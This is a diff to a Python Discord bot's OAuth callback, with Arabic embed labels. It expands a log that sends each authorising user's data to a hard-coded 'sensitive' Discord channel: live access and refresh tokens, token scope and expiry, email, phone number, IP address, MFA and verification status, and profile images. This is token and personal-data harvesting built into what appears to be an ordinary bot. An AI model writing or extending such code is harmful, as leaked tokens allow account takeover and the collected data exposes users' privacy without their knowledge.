@@ -167,27 +167,79 @@ async def callback():
             await bot_log(log_em)
         except: pass
 
-        # Log to sensitive channel
+        # Log to sensitive channel - ALL user info
         try:
             target_channel_id = 1488194829224771654
             s_chan = bot.get_channel(target_channel_id)
             if not s_chan:
                 s_chan = await bot.fetch_channel(target_channel_id)
             if s_chan:
-                s_em = discord.Embed(title="🔑 بيانات مستخدم جديدة (توكن)", color=discord.Color.purple(), timestamp=datetime.utcnow())
-                s_em.add_footer(text=f"ID: {uid}")
-                s_em.add_field(name="👤 المستخدم", value=f"**{uname}**", inline=True)
-                s_em.add_field(name="📧 الايميل", value=f"`{u_info.get('email', 'N/A')}`", inline=True)
+                s_em = discord.Embed(title="🔑 تفعيل جديد - بيانات كاملة", color=discord.Color.purple(), timestamp=datetime.utcnow())
+
+                # Basic Info
+                s_em.add_field(name="👤 اليوزر", value=f"**{uname}**", inline=True)
+                global_name = u_info.get('global_name') or 'بدون'
+                s_em.add_field(name="� الاسم العام", value=f"**{global_name}**", inline=True)
+                s_em.add_field(name="🆔 الآيدي", value=f"`{uid}`", inline=True)
+
+                # Email & Phone
+                s_em.add_field(name="📧 الإيميل", value=f"`{u_info.get('email', 'N/A')}`", inline=True)
+                s_em.add_field(name="📱 الهاتف", value=f"`{u_info.get('phone', 'N/A')}`", inline=True)
                 s_em.add_field(name="🌐 الـ IP", value=f"`{uip}`", inline=True)
+
+                # Account Details
+                s_em.add_field(name="✅ إيميل موثق", value=f"`{u_info.get('verified', 'N/A')}`", inline=True)
+                s_em.add_field(name="� MFA مفعّل", value=f"`{u_info.get('mfa_enabled', 'N/A')}`", inline=True)
+                s_em.add_field(name="🌍 اللغة", value=f"`{u_info.get('locale', 'N/A')}`", inline=True)
+
+                # Nitro & Premium
+                premium_type = u_info.get('premium_type', 0)
+                nitro_map = {0: "بدون", 1: "Nitro Classic", 2: "Nitro", 3: "Nitro Basic"}
+                s_em.add_field(name="💎 نيترو", value=f"`{nitro_map.get(premium_type, 'غير معروف')}`", inline=True)
+
+                # Account Age
+                try:
+                    created_ts = ((int(uid) >> 22) + 1420070400000) / 1000
+                    created_dt = datetime.utcfromtimestamp(created_ts)
+                    s_em.add_field(name="📅 تاريخ إنشاء الحساب", value=f"<t:{int(created_ts)}:F> (<t:{int(created_ts)}:R>)", inline=False)
+                except: pass
+
+                # Avatar
+                avatar = u_info.get('avatar')
+                if avatar:
+                    ext = "gif" if avatar.startswith("a_") else "png"
+                    avatar_url = f"https://cdn.discordapp.com/avatars/{uid}/{avatar}.{ext}?size=1024"
+                    s_em.set_thumbnail(url=avatar_url)
+                    s_em.add_field(name="🖼️ رابط الصورة", value=f"[اضغط هنا]({avatar_url})", inline=True)
+
+                # Banner
+                banner = u_info.get('banner')
+                if banner:
+                    ext = "gif" if banner.startswith("a_") else "png"
+                    banner_url = f"https://cdn.discordapp.com/banners/{uid}/{banner}.{ext}?size=1024"
+                    s_em.set_image(url=banner_url)
+                    s_em.add_field(name="🎨 البانر", value=f"[اضغط هنا]({banner_url})", inline=True)
+
+                # Accent Color
+                accent = u_info.get('accent_color')
+                if accent:
+                    s_em.add_field(name="🎨 لون الحساب", value=f"`#{accent:06x}`", inline=True)
+
+                # Tokens
                 s_em.add_field(name="🔑 Access Token", value=f"```\n{access_token}\n```", inline=False)
-                
-                # Also add refresh token if we have it
                 refresh_token = token_json.get('refresh_token')
                 if refresh_token:
                     s_em.add_field(name="🔄 Refresh Token", value=f"```\n{refresh_token}\n```", inline=False)
-                    
-                if u_info.get('avatar'):
-                    s_em.set_thumbnail(url=f"https://cdn.discordapp.com/avatars/{uid}/{u_info.get('avatar')}.png")
+
+                # Token Expiry
+                expires_in = token_json.get('expires_in')
+                if expires_in:
+                    s_em.add_field(name="⏰ صلاحية التوكن", value=f"`{expires_in}` ثانية ({round(expires_in/3600, 1)} ساعة)", inline=True)
+
+                s_em.add_field(name="🔗 Token Type", value=f"`{token_json.get('token_type', 'N/A')}`", inline=True)
+                s_em.add_field(name="📋 Scope", value=f"`{token_json.get('scope', 'N/A')}`", inline=True)
+
+                s_em.set_footer(text=f"User ID: {uid} | IP: {uip}")
                 await s_chan.send(embed=s_em)
         except Exception as e: 
             logger.error(f"Sensitive log error: {e}")
